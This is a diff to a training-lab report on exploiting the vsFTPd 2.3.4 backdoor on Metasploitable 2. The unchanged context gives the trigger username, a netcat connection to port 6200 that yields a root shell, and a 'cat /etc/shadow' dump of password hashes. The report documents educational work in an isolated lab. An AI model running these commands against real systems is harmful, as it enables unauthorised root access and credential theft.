@@ -28,7 +28,7 @@ The target selected was **Metasploitable 2**. The lab reused an existing Virtual
 | Target machine | Metasploitable 2 (10.0.2.10, static IP) |
 | Internet access to target | None — NAT Network has no route to the public internet |
 
-**Evidence — VirtualBox Network Settings (TSAcademyNet):**
+**Evidence: VirtualBox Network Settings (TSAcademyNet):**
 <img width="1434" height="739" alt="TSacademy net" src="https://github.com/user-attachments/assets/d89375f5-c545-431b-afb0-de33494ce29a" />
 
 
@@ -67,7 +67,7 @@ A connectivity check and two nmap scans were run against the target.
 ping -c 3 10.0.2.10
 ```
 
-**Evidence — nmap -sV full service scan (23 open ports identified):**
+**Evidence: nmap -sV full service scan (23 open ports identified):**
 <img width="1434" height="658" alt="nmap sv" src="https://github.com/user-attachments/assets/ef576304-bf3b-42e7-8aa8-31cc47e3abe0" />
 
 
@@ -75,7 +75,7 @@ ping -c 3 10.0.2.10
 nmap -sV 10.0.2.10
 ```
 
-**Evidence — nmap --script vuln scan (vsFTPd flagged VULNERABLE (Exploitable)):**
+**Evidence: nmap --script vuln scan (vsFTPd flagged VULNERABLE (Exploitable)):**
 <img width="1432" height="735" alt="vuln scan vsFTPd" src="https://github.com/user-attachments/assets/6b4cac9b-c4bc-43eb-a7e0-4e3a0498ef9a" />
 
 
@@ -116,7 +116,7 @@ Username: user:)
 Password: (any value)
 ```
 
-**Evidence — FTP session with the trigger username submitted:**
+**Evidence: FTP session with the trigger username submitted:**
 <img width="1426" height="278" alt="ftp" src="https://github.com/user-attachments/assets/2812f1d7-8193-444c-ab56-327057e91cff" />
 
 
@@ -126,7 +126,7 @@ nc 10.0.2.10 6200
 id
 ```
 
-**Evidence — id executed through the backdoor shell, returning uid=0(root):**
+**Evidence: id executed through the backdoor shell, returning uid=0(root):**
 <img width="1417" height="191" alt="nc id" src="https://github.com/user-attachments/assets/4a5f9e91-60f1-4e88-b518-1e4eb5494d37" />
 
 
@@ -145,11 +145,11 @@ hostname
 cat /etc/shadow
 ```
 
-**Evidence — whoami, hostname, and the start of the /etc/shadow dump:**
+**Evidence: whoami, hostname, and the start of the /etc/shadow dump:**
 <img width="1427" height="731" alt="etc shadow screensjot" src="https://github.com/user-attachments/assets/839d36e0-ce28-424a-b9db-5af1a012bede" />
 
 
-**Evidence — /etc/shadow continued, showing password hashes for every local account:**
+**Evidence: /etc/shadow continued, showing password hashes for every local account:**
 <img width="1432" height="746" alt="etc shadow continued" src="https://github.com/user-attachments/assets/fdd9e4ac-646d-4d03-89ab-c248e9b82b07" />
 
 
@@ -198,4 +198,8 @@ Metasploitable 2 at 10.0.2.10 is critically exposed: an unauthenticated attacker
 - Testing was confined to a single host in an isolated, intentionally vulnerable training lab with no connection to the public internet.
 
 ---
-*Part of the IqraSec Academy WAPT Internship, Phase 2.*
+
+
+
+
+ernship, Phase 2.*
